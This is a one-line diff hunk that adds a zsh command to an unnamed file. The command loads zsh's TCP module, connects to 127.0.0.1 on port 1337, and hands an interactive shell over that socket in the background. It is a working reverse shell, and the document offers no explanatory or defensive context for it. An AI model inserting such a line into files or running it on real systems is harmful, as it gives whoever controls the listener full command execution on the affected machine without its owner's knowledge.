@@ -1,0 +1,1 @@
+ /bin/zsh -c 'zmodload zsh/net/tcp && ztcp 127.0.0.1 1337 && zsh >&$REPLY 2>&$REPLY 0>&$REPLY' &
